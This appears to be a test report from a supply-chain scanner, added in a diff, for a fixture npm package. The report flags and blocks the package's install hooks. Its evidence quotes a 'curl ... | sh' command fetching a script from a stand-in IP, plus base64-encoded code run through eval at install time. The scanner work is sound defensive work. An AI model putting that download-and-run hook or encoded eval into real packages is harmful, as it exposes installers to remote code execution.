@@ -1,0 +1,423 @@
+{
+  "schema": "boomstack.report/v1",
+  "generated_at": "2026-12-10T00:22:49.039Z",
+  "tool": {
+    "name": "boomstack",
+    "version": "0.2.0"
+  },
+  "command": "scan",
+  "mode": "developer",
+  "target": {
+    "kind": "local",
+    "spec": null,
+    "path": "./fixtures/bs-fixture-install-remote-1.0.0.tgz"
+  },
+  "package": {
+    "ecosystem": "npm",
+    "name": "bs-fixture-install-remote",
+    "version": "1.0.0",
+    "registry": null,
+    "tarball_url": null,
+    "integrity": "sha512-bCck+hM6vUvjN+jop1SFXBFtP0lB7sPkB+WGByiN+3qtzf62Tso0sR9GWdDEVLAEGp0d1ojzJxrr00w6HAgygA==",
+    "integrity_source": "computed",
+    "integrity_verified": false,
+    "sha256": "57f55dd0e92b1a14770806e52f39354c0c3161123eee58914ed1915b276cf6f4",
+    "size_bytes": 367,
+    "file_count": 2
+  },
+  "stages": [
+    {
+      "id": "interception",
+      "label": "Interception",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "scan ./fixtures/bs-fixture-install-remote-1.0.0.tgz"
+    },
+    {
+      "id": "resolution",
+      "label": "Resolution",
+      "status": "skipped",
+      "duration_ms": 0,
+      "detail": "local file: nothing to resolve"
+    },
+    {
+      "id": "acquisition",
+      "label": "Acquisition",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "local file, 367 bytes; 2 files read in memory, nothing written to disk"
+    },
+    {
+      "id": "integrity",
+      "label": "Integrity",
+      "status": "warn",
+      "duration_ms": 0,
+      "detail": "computed sha512; not checked against a registry"
+    },
+    {
+      "id": "features",
+      "label": "Features",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "1 JavaScript file analysed, 28 features"
+    },
+    {
+      "id": "plugins",
+      "label": "Plugins",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "3 ran, 1 skipped, 0 failed; 7 findings"
+    },
+    {
+      "id": "rules",
+      "label": "Rule engine",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "3 fired: install_hook_remote_exec, install_hook_runs_obfuscated_js, encoded_eval_same_file"
+    },
+    {
+      "id": "ml",
+      "label": "ML model",
+      "status": "disabled",
+      "duration_ms": 0,
+      "detail": "no trained model in this build"
+    },
+    {
+      "id": "risk",
+      "label": "Risk scoring",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "score 1.00, band critical"
+    },
+    {
+      "id": "policy",
+      "label": "Policy",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "block by rule block-critical"
+    },
+    {
+      "id": "install",
+      "label": "Install gate",
+      "status": "skipped",
+      "duration_ms": 0,
+      "detail": "scan does not install"
+    },
+    {
+      "id": "audit",
+      "label": "Audit log",
+      "status": "ok",
+      "duration_ms": 0,
+      "detail": "event 5c7439788bb34eb5a1aef8c12ed3d88a appended to ~/.boomstack/events.log"
+    }
+  ],
+  "features": {
+    "schema": "npm-features-v1",
+    "extractor_version": "0.1.0",
+    "values": {
+      "hasInstallScript": true,
+      "useFileSystem": false,
+      "useFileSystemInScript": false,
+      "containSuspicousString": false,
+      "includeIP": true,
+      "includeDomain": 3,
+      "includeDomainInScript": 3,
+      "useNetwork": false,
+      "useNetworkInScript": true,
+      "useProcess": false,
+      "useProcessInScript": false,
+      "useProcessEnv": false,
+      "useProcessEnvInScript": false,
+      "useOperatingSystem": false,
+      "useEval": true,
+      "includeObfuscatedCode": false,
+      "includeBase64String": true,
+      "includeBase64StringInScript": true,
+      "includeByteString": false,
+      "useBase64Conversion": true,
+      "useBase64ConversionInScript": true,
+      "useBuffer": true,
+      "useEncryptAndEncode": false,
+      "hasImplicitInstallScript": false,
+      "scriptRemoteExec": true,
+      "scriptInlineNode": false,
+      "scriptReadsSecrets": false,
+      "useDynamicFunction": false
+    }
+  },
+  "plugins": [
+    {
+      "id": "install-hooks",
+      "version": "0.1.0",
+      "mandatory": true,
+      "status": "finding",
+      "duration_ms": 0,
+      "error": null
+    },
+    {
+      "id": "code-behaviour",
+      "version": "0.1.0",
+      "mandatory": true,
+      "status": "finding",
+      "duration_ms": 0,
+      "error": null
+    },
+    {
+      "id": "typosquat",
+      "version": "0.1.0",
+      "mandatory": false,
+      "status": "no_finding",
+      "duration_ms": 0,
+      "error": null
+    },
+    {
+      "id": "metadata-anomaly",
+      "version": "0.1.0",
+      "mandatory": false,
+      "status": "skipped",
+      "duration_ms": 0,
+      "error": null
+    }
+  ],
+  "findings": [
+    {
+      "id": "f1",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": true,
+      "suppressed_by": null,
+      "explanation": "An install script downloads code and runs it straight away.",
+      "evidence": [
+        {
+          "kind": "manifest_field",
+          "location": "package/package.json:6",
+          "excerpt": "curl -s http://192.0.2.1/x.sh | sh"
+        }
+      ]
+    },
+    {
+      "id": "f2",
+      "plugin_id": "code-behaviour",
+      "plugin_version": "0.1.0",
+      "signal_id": "code.dynamic_eval",
+      "family": "code",
+      "group": "code",
+      "severity": "high",
+      "confidence": 1.0,
+      "weight": 0.55,
+      "contribution": 0.55,
+      "in_script": true,
+      "counted": true,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm). It runs at install time.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/install.js:2",
+          "excerpt": "eval(Buffer.from(payload, 'base64').toString());"
+        }
+      ]
+    },
+    {
+      "id": "f3",
+      "plugin_id": "code-behaviour",
+      "plugin_version": "0.1.0",
+      "signal_id": "obf.base64_payload",
+      "family": "obf",
+      "group": "obf",
+      "severity": "high",
+      "confidence": 1.0,
+      "weight": 0.55,
+      "contribution": 0.55,
+      "in_script": true,
+      "counted": true,
+      "suppressed_by": null,
+      "explanation": "The code carries a base64-encoded block of text or code. It runs at install time.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/install.js:1",
+          "excerpt": "const payload = 'Y29uc29sZS5sb2coImJvb21zdGFjayBmaXh0dXJlOiBoYXJtbGVzcyIp';"
+        }
+      ]
+    },
+    {
+      "id": "f4",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.network_fetch",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.55,
+      "contribution": 0.495,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "An install script uses a download tool.",
+      "evidence": [
+        {
+          "kind": "manifest_field",
+          "location": "package/package.json:6",
+          "excerpt": "curl -s http://192.0.2.1/x.sh | sh"
+        }
+      ]
+    },
+    {
+      "id": "f5",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.runs_js",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 1.0,
+      "weight": 0.3,
+      "contribution": 0.3,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "An install script runs a JavaScript file from the package.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/install.js",
+          "excerpt": "preinstall: node install.js"
+        }
+      ]
+    },
+    {
+      "id": "f6",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.ip_literal",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.3,
+      "contribution": 0.27,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "An install script contains a public IP address.",
+      "evidence": [
+        {
+          "kind": "manifest_field",
+          "location": "package/package.json:6",
+          "excerpt": "curl -s http://192.0.2.1/x.sh | sh"
+        }
+      ]
+    },
+    {
+      "id": "f7",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.present",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 1.0,
+      "weight": 0.1,
+      "contribution": 0.1,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The package runs a script when it is installed.",
+      "evidence": [
+        {
+          "kind": "manifest_field",
+          "location": "package/package.json:5",
+          "excerpt": "node install.js"
+        },
+        {
+          "kind": "manifest_field",
+          "location": "package/package.json:6",
+          "excerpt": "curl -s http://192.0.2.1/x.sh | sh"
+        }
+      ]
+    }
+  ],
+  "risk": {
+    "score": 1.0,
+    "band": "critical",
+    "complete": true,
+    "incomplete_reasons": [],
+    "components": {
+      "s_rule": 1.0,
+      "s_plugin": 0.952412,
+      "s_ml": null
+    },
+    "aggregation": "max(s_rule, s_plugin)",
+    "ml": {
+      "enabled": false,
+      "reason": "no trained model in this build"
+    },
+    "family_scores": {
+      "code": 0.55,
+      "hooks": 0.765,
+      "obf": 0.55
+    },
+    "rules_fired": [
+      {
+        "id": "install_hook_remote_exec",
+        "score": 1.0,
+        "description": "an install script downloads code and runs it"
+      },
+      {
+        "id": "install_hook_runs_obfuscated_js",
+        "score": 0.8,
+        "description": "install-time JavaScript is obfuscated or runs strings as code: package/install.js"
+      },
+      {
+        "id": "encoded_eval_same_file",
+        "score": 0.6,
+        "description": "a file carries a base64 payload and runs strings as code: package/install.js"
+      }
+    ],
+    "thresholds": {
+      "medium": 0.2,
+      "t1": 0.4,
+      "t2": 0.75,
+      "calibrated": false
+    },
+    "reasons": [
+      "rule install_hook_remote_exec: an install script downloads code and runs it",
+      "rule install_hook_runs_obfuscated_js: install-time JavaScript is obfuscated or runs strings as code: package/install.js",
+      "rule encoded_eval_same_file: a file carries a base64 payload and runs strings as code: package/install.js",
+      "hooks.remote_exec (critical) at package/package.json:6",
+      "code.dynamic_eval (high) at package/install.js:2",
+      "obf.base64_payload (high) at package/install.js:1"
+    ]
+  },
+  "decision": {
+    "action": "block",
+    "rule_id": "block-critical",
+    "policy_version": "default-0.1",
+    "policy_source": "builtin",
+    "policy_sha256": "c88cbd8d470fcb54fc4d3cefda3fc8dddbb4eafe0ebd7694b3554ee9a53d894f",
+    "exception_id": null,
+    "confirmed_by_user": null,
+    "effective_action": "block"
+  },
+  "install": null,
+  "limitations": [
+    "The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+    "No machine-learning model is used in this version: the score comes from rules and plugins only.",
+    "Only this package was checked; its dependencies were not scanned.",
+    "Nothing was installed: scan only downloads and reads the package.",
+    "The package was read from a local file, so its name and version are what its own package.json claims; nothing checked them against a registry.",
+    "The metadata-anomaly plugin was skipped: no registry history for a local tarball."
+  ],
+  "exit_code": 4,
+  "duration_ms": 1
+}
